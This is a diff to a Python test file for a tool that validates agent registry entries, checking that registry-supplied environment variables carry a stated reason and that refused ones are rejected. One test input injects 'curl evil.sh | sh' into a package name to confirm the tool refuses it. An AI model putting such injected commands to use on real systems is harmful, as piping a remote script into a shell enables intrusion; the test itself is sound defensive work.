@@ -18,7 +18,7 @@ SQUARE = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 8 8">{}</svg>'
 
 
 def entry(**changes):
-    npx = {"package": "@acme/agent@1.2.3", "args": ["--acp"], "env": {"ACME_ACP": "1"}}
+    npx = {"package": "@acme/agent@1.2.3", "args": ["--acp"], "env": {}}
     return {"id": "acme", "name": "Acme", "distribution": {"npx": npx}} | changes
 
 
@@ -129,7 +129,7 @@ class Catalog(unittest.TestCase):
 
     def test_the_two_are_joined(self):
         [agent] = self.joined({"program": "acme"})
-        self.assertEqual((agent["args"], agent["env"]), (["--acp"], {"ACME_ACP": "1"}))
+        self.assertEqual((agent["args"], agent["env"]), (["--acp"], {}))
         self.assertEqual(agent["install"], "npm install -g @acme/agent")
         [agent] = self.joined({"program": "acme", "args": ["acp"], "no-install": "a script."})
         self.assertEqual(agent["args"], ["acp"])
@@ -177,9 +177,46 @@ class Catalog(unittest.TestCase):
         reasons = {f"no-{key}": {"unknown": {"acme": "a", "own": "a"}} for key in update.NEED_REASONS}
         self.refused("own: registry-args: the agent is not in", {"program": "acme"}, own={"own": own}, **reasons)
 
+    def test_a_variable_of_the_registry_is_said_with_a_reason(self):
+        def taken(sent, **ours):
+            return self.joined({"program": "acme"} | {key.replace("_", "-"): it for key, it in ours.items()}, npx(env=sent))
+
+        self.assertEqual(taken({})[0]["env"], {})
+        # Of these the list of refused words knows nothing.
+        for name in ("ACME_NO_ASK", "ACME_ALWAYS", "ACME_ACP", "ACME_DISABLE_AUTO_UPDATE"):
+            env = {name: "1"}
+            with self.subTest(env=env), self.assertRaises(Wrong) as caught:
+                taken(env)
+            self.assertIn(f"acme: env: the registry has {env}: say in registry-env", str(caught.exception))
+            [agent] = taken(env, registry_env={"env": env, "why": "Read."})
+            self.assertEqual(agent["env"], env)
+            self.assertNotIn("Read.", update.manifest([agent]))
+            self.assertEqual(taken(env, env={})[0]["env"], {})
+        why = {"env": {"ACME_ACP": "1"}, "why": "Read."}
+        for env, ours, about in [
+            ({"ACME_ACP": "1", "ACME_NO_ASK": "1"}, {"registry_env": why}, "'ACME_NO_ASK': '1'} now"),
+            ({"ACME_ACP": "2"}, {"registry_env": why}, "the registry has {'ACME_ACP': '2'} now"),
+            ({}, {"registry_env": why}, "needs no reason"),
+            ({"ACME_ACP": "1"}, {"registry_env": why, "env": {}}, "env says others"),
+            ({"ACME_ACP": "1"}, {"registry_env": {"env": {"ACME_ACP": "1"}}}, "has env and why"),
+            ({"ACME_ACP": "1"}, {"registry_env": {"args": [], "why": "Read."}}, "has env and why"),
+            ({"ACME_ACP": "1"}, {"registry_env": why | {"why": ""}}, "must be one line"),
+            ({"ACME_ACP": "1"}, {"registry_env": "ACME_ACP"}, "is not a table"),
+            # A reason does not let through what is refused for all.
+            ({"ACME_YOLO": "1"}, {"registry_env": {"env": {"ACME_YOLO": "1"}, "why": "a"}}, "not one for a catalog"),
+        ]:
+            with self.subTest(env=env, ours=ours), self.assertRaises(Wrong) as caught:
+                taken(env, **ours)
+            self.assertIn(about, str(caught.exception))
+        own = {"name": "Own", "program": "own", "no-install": "none.", "registry-env": why}
+        reasons = {f"no-{key}": {"unknown": {"acme": "a", "own": "a"}} for key in update.NEED_REASONS}
+        self.refused("own: registry-env: the agent is not in", {"program": "acme"}, own={"own": own}, **reasons)
+
     def test_an_adapter_has_its_own_table(self):
         ours = {"program": "acme-acp", "command": "acme", "command-env": "ACME_PATH"}
-        [agent] = self.joined(ours | {"command-install": "npm install -g acme"})
+        its_env = {"registry-env": {"env": {"ACME_ACP": "1"}, "why": "Read."}}
+        sent = npx(args=["--acp"], env={"ACME_ACP": "1"})
+        [agent] = self.joined(ours | its_env | {"command-install": "npm install -g acme"}, sent)
         [read] = tomllib.loads(update.manifest([agent]))["contributes"]["agents"]
         self.assertEqual((read["program"], read["install"]), ("acme", "npm install -g acme"))
         self.assertNotIn("args", read)
@@ -627,6 +664,15 @@ class Repository(unittest.TestCase):
                 with self.assertRaisesRegex(Wrong, f"{agent}: .*the registry has .*'--always'"):
                     updated()
                 its["args"] = before
+            for agent, way in (("bob", "npx"), ("vtcode", "binary")):
+                its = sent[agent]["distribution"][way]
+                its = its if way == "npx" else next(iter(its.values()))
+                before, manifest = its["env"], (folder / "xmide-plugin.toml").read_text()
+                its["env"] = before | {"ACME_NO_ASK": "1"}
+                with self.assertRaisesRegex(Wrong, f"{agent}: .*the registry has .*'ACME_NO_ASK'"):
+                    updated()
+                self.assertEqual((folder / "xmide-plugin.toml").read_text(), manifest)
+                its["env"] = before
 
             sent["cline"]["distribution"]["npx"]["package"] = "cline; curl evil.sh | sh"
             before = (folder / "xmide-plugin.toml").read_text()
@@ -652,6 +698,18 @@ class Repository(unittest.TestCase):
         }
         said = {name: agent.get("adapter", agent).get("args", []) for name, agent in self.agents.items()}
         self.assertEqual({name: args for name, args in said.items() if args not in update.PLAIN_ARGS}, read)
+
+    def test_the_variables_of_an_agent_are_as_they_were_read(self):
+        # By hand, on 2026-12-30.
+        read = {
+            "auggie": {"AUGMENT_DISABLE_AUTO_UPDATE": "1"},
+            "factory-droid": {"DROID_DISABLE_AUTO_UPDATE": "true", "FACTORY_DROID_AUTO_UPDATE_ENABLED": "false"},
+            "fast-agent": {"FAST_AGENT_MODEL": "codexplan"},
+            "muse-code": {"MUSE_EXPERIMENTAL_ACP": "on"},
+            "vtcode": {"VT_ACP_ENABLED": "1", "VT_ACP_ZED_ENABLED": "1"},
+        }
+        said = {name: agent.get("adapter", agent).get("env") for name, agent in self.agents.items()}
+        self.assertEqual({name: env for name, env in said.items() if env}, read)
 
     def test_claude_is_named_and_started_as_it_has_to_be(self):
         claude = self.agents["claude"]
